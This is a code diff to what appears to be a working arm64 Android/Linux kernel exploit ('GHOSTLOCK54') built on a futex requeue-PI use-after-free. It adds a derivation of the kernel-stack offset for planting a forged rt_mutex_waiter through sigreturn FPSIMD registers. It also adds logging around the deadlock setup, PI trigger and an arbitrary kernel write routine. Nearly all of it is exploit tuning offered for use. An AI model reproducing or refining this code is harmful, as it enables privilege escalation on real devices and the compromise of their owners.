@@ -1,0 +1,146 @@
+--- a/src/kernel_offsets.h
++++ b/src/kernel_offsets.h
+@@ -101,4 +101,36 @@
+ /* ---------------- 7. waiter 栈偏移 ---------------- */
+ #define WAITER_FROM_SYSCALL_SP     UINT64_C(0x1d8)
+ 
++/* ---------------- 8. sigreturn stamp 落点（本内核实测推导） ----------------
++ *
++ * stamp_waiter() 通过改写用户 sigframe 里 fpsimd_context 的 vregs，让
++ * rt_sigreturn 的 restore_fpsimd_context() 把数据拷到自己的内核栈局部
++ * struct user_fpsimd_state fpsimd（vregs 在该结构体偏移 0）上。
++ * 该局部变量必须正好盖住 Y 线程此前 futex_wait_requeue_pi 留在内核栈上、
++ * 已被 remove_waiter() 摘链但 Y->pi_blocked_on 仍指向的 rt_mutex_waiter。
++ *
++ * 本内核 (5.4.210-qgki-g00584b632cf5-dirty) 反汇编推导：
++ *   设 P = 系统调用入口 pt_regs 地址（= 栈顶 - S_FRAME_SIZE 0x140）
++ *
++ *   futex 路径（__arm64_sys_futex -> do_futex, futex_wait_requeue_pi 内联）:
++ *     el0_svc_handler   -0x10
++ *     el0_svc_common    -0x40
++ *     __arm64_sys_futex -0xc0
++ *     do_futex          stp x29,x30,[sp,#-0x60]!  (x29 = sp)
++ *     rt_waiter = x29 - 0xc8
++ *     => rt_waiter = P - (0x10+0x40+0xc0+0x60+0xc8) = P - 0x238
++ *
++ *   rt_sigreturn 路径:
++ *     el0_svc_handler   -0x10
++ *     el0_svc_common    -0x40
++ *     __arm64_sys_rt_sigreturn stp x29,x30,[sp,#-0x30]!
++ *     restore_sigframe  sub sp, sp, #0x60
++ *     restore_fpsimd_context stp x29,x30,[sp,#-0x30]! ; sub sp, sp, #0x220
++ *     => local fpsimd = P - (0x10+0x40+0x30+0x60+0x30+0x220) = P - 0x330
++ *
++ *   落点偏移 = (P - 0x238) - (P - 0x330) = 0xf8
++ *   （上游 OPPO 5.4.254 编译产物对应 0x108，帧布局差 0x10，不能照搬）
++ */
++#define SIGSTAMP_WAITER_OFF        UINT64_C(0xf8)
++
+ #endif /* GHOSTLOCK54_KERNEL_OFFSETS_H */
+--- a/src/futex.c
++++ b/src/futex.c
+@@ -58,10 +58,10 @@
+   unsigned char *start = uc->uc_mcontext.__reserved;
+   struct k_fpsimd_context *fp = find_fpsimd(start, start +
+                                              sizeof(uc->uc_mcontext.__reserved));
+-  if (!fp || (size_t)0x108 + 0x50 > sizeof(fp->vregs)) {
++  if (!fp || (size_t)SIGSTAMP_WAITER_OFF + 0x50 > sizeof(fp->vregs)) {
+     atomic_store(&stamp_status, -1); atomic_store(&stamp_done, 1); return;
+   }
+-  uint64_t *w = (uint64_t *)(void *)(fp->vregs + 0x108);
++  uint64_t *w = (uint64_t *)(void *)(fp->vregs + SIGSTAMP_WAITER_OFF);
+   memset(w, 0, 0x50);
+   w[0] = atomic_load(&stamp_parent);
+   w[1] = atomic_load(&stamp_value);
+@@ -109,15 +109,18 @@
+   if (y_leak_only) return NULL;
+ 
+   if (raw_futex(&pi2, LOCK_PI_PRIVATE, 0, 0, NULL, 0) != 0) return NULL;
++  pr_info("Thread Y: locked pi2\n");
+   atomic_store(&y_locked_l2, 1);
+   if (!wait_atomic_ms(&x_locked_l1, 10000)) return NULL;
+   atomic_store(&y_parking, 1);
+ 
+   pr_info("Thread Y: waiting requeue on cond futex...\n");
+-  (void)raw_futex(&cond, WAIT_REQUEUE_PI_PRIVATE, 0, 0, &pi1, 0);
++  long wrv = raw_futex(&cond, WAIT_REQUEUE_PI_PRIVATE, 0, 0, &pi1, 0);
++  pr_info("Thread Y: wait_requeue_pi returned %ld\n", wrv);
+ 
+   pr_info("Thread Y: stamping waiter into kernel stack...\n");
+   int stamped = stamp_waiter(0, 0, k_fake_lock);
++  pr_info("Thread Y: stamp result %d\n", stamped);
+   atomic_store_explicit(&y_done, stamped ? 1 : -1, memory_order_release);
+   for (;;) {
+     if (atomic_exchange(&respray_ready, 0)) {
+@@ -143,6 +146,7 @@
+   pr_info("Thread X spawned\n");
+   if (!wait_atomic_ms(&y_locked_l2, 10000)) return NULL;
+   if (raw_futex(&pi1, LOCK_PI_PRIVATE, 0, 0, NULL, 0) != 0) return NULL;
++  pr_info("Thread X: locked pi1\n");
+   atomic_store(&x_locked_l1, 1);
+   atomic_store(&x_blocking, 1);
+   pr_info("Thread X: blocking on pi2 to form deadlock...\n");
+@@ -176,6 +180,10 @@
+   if (atomic_load(&respray_done) < 0) {
+       pr_error("PI arb-write failed to stamp waiter.\n");
+   }
+-  return trigger_pi() == 0;
++  pr_info("write_value: target=0x%016llx value=0x%016llx lock=0x%016llx, triggering PI\n",
++          (unsigned long long)target, (unsigned long long)value, (unsigned long long)k_fake_lock2);
++  long trc = trigger_pi();
++  pr_info("write_value: trigger_pi -> %ld\n", trc);
++  return trc == 0;
+ }
+ 
+--- a/src/common.h
++++ b/src/common.h
+@@ -37,18 +37,20 @@
+ #define COLOR_YELLOW "\033[33m"
+ #define COLOR_DEFAULT "\033[0m"
+ 
++/* 诊断：每行日志后 fsync，硬复位后仍能在日志文件里看到最后走到哪一步 */
++#define LOG_SYNC() do { fflush(stdout); (void)fsync(STDOUT_FILENO); } while (0)
+ #define pr_error(fmt, ...) do { \
+-        printf(COLOR_RED "[!] " COLOR_DEFAULT fmt, ##__VA_ARGS__); fflush(stdout); \
++        printf(COLOR_RED "[!] " COLOR_DEFAULT fmt, ##__VA_ARGS__); LOG_SYNC(); \
+         exit(-1); \
+     } while (0)
+ #define pr_warning(fmt, ...) do { \
+-        printf(COLOR_RED "[-] " COLOR_DEFAULT fmt, ##__VA_ARGS__); \
++        printf(COLOR_RED "[-] " COLOR_DEFAULT fmt, ##__VA_ARGS__); LOG_SYNC(); \
+     } while (0)
+ #define pr_info(fmt, ...) do { \
+-        printf(COLOR_YELLOW "[*] " COLOR_DEFAULT fmt, ##__VA_ARGS__); \
++        printf(COLOR_YELLOW "[*] " COLOR_DEFAULT fmt, ##__VA_ARGS__); LOG_SYNC(); \
+     } while (0)
+ #define pr_success(fmt, ...) do { \
+-        printf(COLOR_GREEN "[+] " COLOR_DEFAULT fmt, ##__VA_ARGS__); \
++        printf(COLOR_GREEN "[+] " COLOR_DEFAULT fmt, ##__VA_ARGS__); LOG_SYNC(); \
+     } while (0)
+ 
+ #define TIMER(label) pr_info("[T+%.0fms] %s\n", timer_ms(), label)
+--- a/src/main.c
++++ b/src/main.c
+@@ -166,9 +166,11 @@
+   usleep(30000);
+ 
+   long r = raw_futex(&cond, CMP_REQUEUE_PI_PRIVATE, 1, 0, &pi1, 0);
++  pr_info("CMP_REQUEUE_PI result: %ld (expected %d)\n", r, -EDEADLK);
+   cond = 1;
+   __atomic_thread_fence(__ATOMIC_SEQ_CST);
+-  syscall(SYS_tgkill, getpid(), atomic_load(&y_tid), SIGUSR1);
++  long tgr = syscall(SYS_tgkill, getpid(), atomic_load(&y_tid), SIGUSR1);
++  pr_info("tgkill(SIGUSR1) -> %ld\n", tgr);
+ 
+   if (r != -EDEADLK) {
+     pr_error("CMP_REQUEUE_PI result: %ld (Expected: %d)\n", r, -EDEADLK);
+@@ -179,7 +181,9 @@
+   }
+   TIMER("Deadlock detected, waiter armed");
+ 
++  pr_info("settle: trigger_pi...\n");
+   if (trigger_pi() != 0) { pr_error("settle trigger failed\n"); }
++  pr_info("settle: trigger_pi ok\n");
+   usleep(15000);
+   TIMER("Waiter settled into zero-BSS");
+ 
